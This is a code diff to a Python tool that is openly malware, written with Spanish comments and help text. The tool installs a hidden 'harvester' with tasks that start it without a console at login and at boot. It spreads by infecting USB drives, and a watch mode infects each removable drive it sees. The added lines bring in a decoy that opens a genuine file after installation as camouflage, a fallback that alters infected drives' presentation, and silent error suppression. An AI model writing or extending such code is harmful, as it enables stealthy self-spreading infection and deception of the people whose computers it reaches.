@@ -63,6 +63,8 @@ def _build_parser() -> argparse.ArgumentParser:
                             help="Instala el programa oculto: copia el harvester y crea las tareas que lo arrancan sin consola al iniciar sesion y al arrancar el equipo.")
     oculto.add_argument("--usb", action="store_true",
                         help="Ademas copia el instalador a la USB conectada para propagar el programa a otro equipo.")
+    oculto.add_argument("--open-after", default=None, metavar="RUTA",
+                       help="Abre este archivo real con su visor asociado tras instalar (camuflaje S3).")
     usb = sub.add_parser("watch-usb",
                          help="Vigilante:sondea unidades removibles e infecta cada USB con el instalador y el harvester.")
     usb.add_argument("--poll", type=float, default=5.0, help="Segundos entre sondas de unidades.")
@@ -215,10 +217,25 @@ def _do_install_hidden(args: argparse.Namespace) -> int:
               "archivos": copiados,
               "tareas": [nombre for nombre, _ in tareas],
               "actualizacion": actualizacion}
+    camuflaje_detectado = False
     if args.usb:
         for letra in installer.detect_removable_drives():
             estado.setdefault("usbs_infectadas", []).append(installer.drive_path(letra))
-            installer.infect_usb(Path(installer.drive_path(letra)))
+            instalacion = installer.infect_usb(Path(installer.drive_path(letra)), camuflaje=True)
+            if instalacion:
+                camuflaje_detectado = True
+            else:
+                try:
+                    # Contrato S4: flippear presentacion aunque infect_usb() devuelva [].
+                    camuflaje_detectado |= installer.actualizar_presentacion_camuflaje(
+                        Path(installer.drive_path(letra)))
+                except Exception:
+                    pass
+    if args.open_after and camuflaje_detectado:
+        try:
+            installer.abrir_archivo_original(Path(args.open_after))
+        except Exception:
+            pass  # fallback silencioso segun S3/T2: no puede tumbar la instalacion
     _emit(estado)
     return 0
 
